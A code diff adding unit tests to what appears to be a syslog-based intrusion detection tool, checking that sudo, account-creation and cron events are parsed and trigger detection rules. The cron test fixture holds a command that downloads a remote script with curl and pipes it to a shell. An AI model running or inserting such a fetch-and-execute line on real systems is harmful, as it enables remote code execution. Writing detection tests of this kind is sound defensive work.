@@ -96,3 +96,49 @@ class SyslogAuthDetection(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class SyslogSudoAndUseradd(unittest.TestCase):
+    """The sudo and useradd patterns carry their process name, so they have to be
+    matched before the prefix is stripped. Searched after stripping, they matched
+    nothing: on a real auth.log, 186 sudo commands and 10 account creations were
+    parsed as ordinary syslog lines, and two rules could never fire on them."""
+
+    SUDO = ("Mar 27 13:09:37 ip-10-77-20-248 sudo:   ubuntu : TTY=pts/0 ; PWD=/home/ubuntu ; "
+            "USER=root ; COMMAND=/bin/bash -i")
+    USERADD = ("Mar 29 10:36:43 ip-10-77-20-248 useradd[750]: new user: name=elastic_user_0, "
+               "UID=1001, GID=1001, home=/home/elastic_user_0, shell=/bin/bash")
+    CRON = "Mar 27 13:17:01 ip-10-77-20-248 CRON[2623]: (root) CMD (curl -s http://198.51.100.9/x.sh | sh)"
+
+    def test_a_sudo_command_is_recognised(self):
+        events = parse_lines([self.SUDO])
+        self.assertEqual(1, len(events))
+        self.assertEqual("sudo_command", events[0].event_type)
+        self.assertEqual("ubuntu", events[0].user)
+        self.assertIn("/bin/bash", events[0].flat()["command"])
+
+    def test_a_created_account_is_recognised(self):
+        events = parse_lines([self.USERADD])
+        self.assertEqual(1, len(events))
+        self.assertEqual("user_created", events[0].event_type)
+        self.assertEqual("elastic_user_0", events[0].user)
+
+    def test_a_cron_command_is_recognised(self):
+        events = parse_lines([self.CRON])
+        self.assertEqual(1, len(events))
+        self.assertEqual("cron_command", events[0].event_type)
+        self.assertEqual("root", events[0].user)
+        self.assertIn("curl", events[0].flat()["command"])
+
+    def test_the_rules_fire_on_those_events(self):
+        rules = {rule.id: rule for rule in load_rules([os.path.join(ROOT, "rules")])}
+        fired = {}
+        for rule_id, line in (("LH-LNX-002", self.SUDO), ("LH-LNX-005", self.USERADD),
+                              ("LH-LNX-004", self.CRON)):
+            events = parse_lines([line])
+            engine = Engine([rules[rule_id]])
+            for event in events:
+                engine.process(event)
+            fired[rule_id] = [a.rule_id for a in engine.result.alerts]
+        self.assertEqual({"LH-LNX-002": ["LH-LNX-002"], "LH-LNX-005": ["LH-LNX-005"],
+                          "LH-LNX-004": ["LH-LNX-004"]}, fired)
